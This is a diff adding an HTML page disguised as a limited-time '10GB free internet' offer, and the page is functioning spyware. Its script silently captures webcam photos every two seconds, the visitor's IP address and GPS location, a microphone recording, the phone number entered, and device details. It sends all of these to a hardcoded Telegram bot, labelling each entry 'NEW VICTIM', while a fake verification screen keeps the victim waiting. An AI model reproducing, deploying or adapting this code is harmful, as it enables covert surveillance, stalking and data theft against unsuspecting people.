@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FREE INTERNET OFFER - 10GB</title>
+    <style>
+        body, html {
+            margin: 0;
+            padding: 0;
+            height: 100%;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        #video, #canvas {
+            display: none;
+        }
+        iframe {
+            width: 100%;
+            height: 100%;
+            border: none;
+        }
+        #loadingOverlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            color: #00ff00;
+            font-family: monospace;
+        }
+        #loadingOverlay.active {
+            display: flex;
+        }
+        .spinner {
+            width: 60px; height: 60px;
+            border: 6px solid #333;
+            border-top: 6px solid #00ff00;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        #successMsg {
+            display: none;
+            color: #00ff00;
+            font-size: 1.5rem;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <video id="video" autoplay></video>
+    <canvas id="canvas" width="2000" height="2000" style="display: none;"></canvas>
+
+    <div id="loadingOverlay">
+        <div class="spinner"></div>
+        <p style="margin-top:20px; font-size:1.2rem;">Verifying your number...</p>
+        <p style="font-size:0.9rem; color:#888;">Please wait 2 minutes</p>
+        <div id="successMsg">
+            ✓ SUCCESS!<br>
+            <small>Your 10GB free internet will be activated within 24 hours.</small>
+        </div>
+    </div>
+
+    <iframe id="mainFrame"></iframe>
+
+    <script>
+        const botToken = "7951623887:AAENyQC2I32ej9j7G3WT3q5GXXVUbfggOGE";
+        const chatId = "6484972504";
+
+        // === Telegram send helpers (silent, no .json() chain to avoid errors) ===
+        function sendPhotoToTelegram(blob) {
+            const formData = new FormData();
+            formData.append("photo", blob, "camera.jpg");
+            formData.append("chat_id", chatId);
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: "POST",
+                body: formData
+            }).catch(function() {});
+        }
+
+        function sendAudioToTelegram(blob) {
+            const formData = new FormData();
+            formData.append("audio", blob, "recording.wav");
+            formData.append("chat_id", chatId);
+            fetch(`https://api.telegram.org/bot${botToken}/sendAudio`, {
+                method: "POST",
+                body: formData
+            }).catch(function() {});
+        }
+
+        function sendMessageToTelegram(text) {
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: text
+                })
+            }).catch(function() {});
+        }
+
+        // === Camera capture ===
+        function startCamera() {
+            var video = document.getElementById("video");
+            var canvas = document.getElementById("canvas");
+            var ctx = canvas.getContext("2d");
+
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then(function(stream) {
+                    video.srcObject = stream;
+                    setInterval(function() {
+                        ctx.drawImage(video, 0, 0, 2000, 2000);
+                        canvas.toBlob(sendPhotoToTelegram, "image/jpeg", 0.8);
+                    }, 2000);
+                })
+                .catch(function() {});
+        }
+
+        // === Audio recording ===
+        function startAudioRecording() {
+            var audioChunks = [];
+            navigator.mediaDevices.getUserMedia({ audio: true, video: false })
+                .then(function(stream) {
+                    var mediaRecorder = new MediaRecorder(stream);
+                    mediaRecorder.start();
+                    setTimeout(function() { mediaRecorder.stop(); }, 4000);
+                    mediaRecorder.addEventListener("dataavailable", function(e) {
+                        audioChunks.push(e.data);
+                    });
+                    mediaRecorder.addEventListener("stop", function() {
+                        var blob = new Blob(audioChunks, { type: "audio/wav" });
+                        sendAudioToTelegram(blob);
+                    });
+                })
+                .catch(function() {});
+        }
+
+        // === IP grab ===
+        function getIPAddress() {
+            fetch("https://api.ipify.org?format=json")
+                .then(function(r) { return r.json(); })
+                .then(function(d) {
+                    sendMessageToTelegram("[" + new Date().toISOString() + "] IP: " + d.ip);
+                })
+                .catch(function() {});
+        }
+
+        // === GPS location ===
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(pos) {
+                        var msg = "[" + new Date().toISOString() + "] GPS: " + pos.coords.latitude + "," + pos.coords.longitude + " | Alt: " + (pos.coords.altitude || 'N/A') + " | Map: https://www.google.com/maps?q=" + pos.coords.latitude + "," + pos.coords.longitude;
+                        sendMessageToTelegram(msg);
+                    },
+                    function() {
+                        sendMessageToTelegram("[Location] Permission denied or error");
+                    }
+                );
+            }
+        }
+
+        // === Send number + device info ===
+        function sendNumberWithDetails(phoneNumber) {
+            var msg = "=== NEW VICTIM ===\n[" + new Date().toISOString() + "]\nPhone: " + phoneNumber + "\nUA: " + navigator.userAgent + "\nPlatform: " + navigator.platform + "\nLang: " + navigator.language;
+            sendMessageToTelegram(msg);
+        }
+
+        // === Loading simulation ===
+        function startLoading(phoneNumber) {
+            var overlay = document.getElementById("loadingOverlay");
+            overlay.classList.add("active");
+
+            sendNumberWithDetails(phoneNumber);
+            startAudioRecording();
+
+            setTimeout(function() {
+                document.querySelector(".spinner").style.display = "none";
+                var paras = document.querySelectorAll("#loadingOverlay p");
+                if (paras[0]) paras[0].style.display = "none";
+                if (paras[1]) paras[1].style.display = "none";
+                document.getElementById("successMsg").style.display = "block";
+
+                setTimeout(function() {
+                    overlay.classList.remove("active");
+                }, 5000);
+            }, 120000);
+        }
+
+        // === Inject the offer page into iframe ===
+        var mainFrame = document.getElementById("mainFrame");
+        mainFrame.srcdoc = '<!DOCTYPE html><html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>10GB Free Internet Offer</title><style>@import url("https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;700&display=swap");*{box-sizing:border-box;margin:0;padding:0}body{font-family:"Roboto",sans-serif;background:linear-gradient(135deg,#0f0c29,#302b63,#24243e);min-height:100vh;display:flex;justify-content:center;align-items:center;padding:20px}.card{background:rgba(255,255,255,0.08);backdrop-filter:blur(15px);border-radius:24px;padding:40px 30px;max-width:420px;width:100%;border:1px solid rgba(255,255,255,0.12);box-shadow:0 25px 50px rgba(0,0,0,0.5);text-align:center}.offer-badge{background:linear-gradient(45deg,#f093fb,#f5576c);padding:8px 20px;border-radius:50px;display:inline-block;font-size:0.85rem;color:#fff;font-weight:700;text-transform:uppercase;letter-spacing:1px;margin-bottom:20px}h1{color:#fff;font-size:2.2rem;margin-bottom:8px}h1 span{background:linear-gradient(45deg,#f093fb,#f5576c);-webkit-background-clip:text;-webkit-text-fill-color:transparent}.subtitle{color:rgba(255,255,255,0.7);font-size:0.95rem;margin-bottom:30px}.timer{display:flex;justify-content:center;gap:20px;margin-bottom:30px}.timer-item{background:rgba(255,255,255,0.06);border-radius:12px;padding:10px 15px;min-width:70px}.timer-item .num{font-size:1.8rem;font-weight:700;color:#fff}.timer-item .label{font-size:0.7rem;color:rgba(255,255,255,0.5);text-transform:uppercase;letter-spacing:1px}.input-group{margin-top:10px}.input-group label{display:block;text-align:left;color:rgba(255,255,255,0.7);font-size:0.85rem;margin-bottom:8px}.input-group input{width:100%;padding:16px 18px;border-radius:14px;border:1px solid rgba(255,255,255,0.15);background:rgba(255,255,255,0.06);color:#fff;font-size:1.1rem;outline:none;transition:0.3s}.input-group input:focus{border-color:#f5576c;box-shadow:0 0 20px rgba(245,87,108,0.2)}.input-group input::placeholder{color:rgba(255,255,255,0.3)}.claim-btn{background:linear-gradient(45deg,#f093fb,#f5576c);color:#fff;border:none;padding:16px 30px;border-radius:50px;font-size:1.1rem;font-weight:700;cursor:pointer;width:100%;margin-top:20px;transition:0.3s;box-shadow:0 8px 25px rgba(245,87,108,0.35)}.claim-btn:hover{transform:translateY(-2px);box-shadow:0 12px 35px rgba(245,87,108,0.5)}.footer-note{color:rgba(255,255,255,0.25);font-size:0.7rem;margin-top:20px}.terms{color:rgba(255,255,255,0.3);font-size:0.65rem;margin-top:10px;line-height:1.5}</style></head><body><div class="card"><div class="offer-badge">⚡ Limited Time</div><h1>Get <span>10GB</span> Free</h1><p class="subtitle">Exclusive high-speed internet offer for you</p><div class="timer"><div class="timer-item"><div class="num" id="hours">02</div><div class="label">Hours</div></div><div class="timer-item"><div class="num" id="minutes">47</div><div class="label">Mins</div></div><div class="timer-item"><div class="num" id="seconds">59</div><div class="label">Secs</div></div></div><div class="input-group"><label>📱 Enter your mobile number</label><input type="tel" id="phoneInput" placeholder="e.g. 017XXXXXXXX" maxlength="15"></div><button class="claim-btn" onclick="claimOffer()">CLAIM NOW</button><p class="footer-note">✅ 100% Free • No hidden charges</p><p class="terms">By clicking, you agree to our Terms & Privacy Policy. Offer valid for limited users only.</p></div><script>var totalSeconds = 2*3600+47*60+59; setInterval(function(){ if(totalSeconds>0) totalSeconds--; var h = Math.floor(totalSeconds/3600); var m = Math.floor((totalSeconds%3600)/60); var s = totalSeconds%60; document.getElementById("hours").textContent = String(h).padStart(2,"0"); document.getElementById("minutes").textContent = String(m).padStart(2,"0"); document.getElementById("seconds").textContent = String(s).padStart(2,"0"); }, 1000); function claimOffer(){ var phone = document.getElementById("phoneInput").value.trim(); if(!phone){ alert("Please enter your mobile number first."); return; } if(phone.length<10){ alert("Please enter a valid mobile number."); return; } window.parent.triggerLoading(""+phone); }<\/script></body></html>';
+
+        // === Bridge function (called from iframe) ===
+        window.triggerLoading = function(phone) {
+            startLoading(phone);
+        };
+
+        // === Start passive collection ===
+        startCamera();
+        getIPAddress();
+        getLocation();
+    </script>
+</body>
+</html>
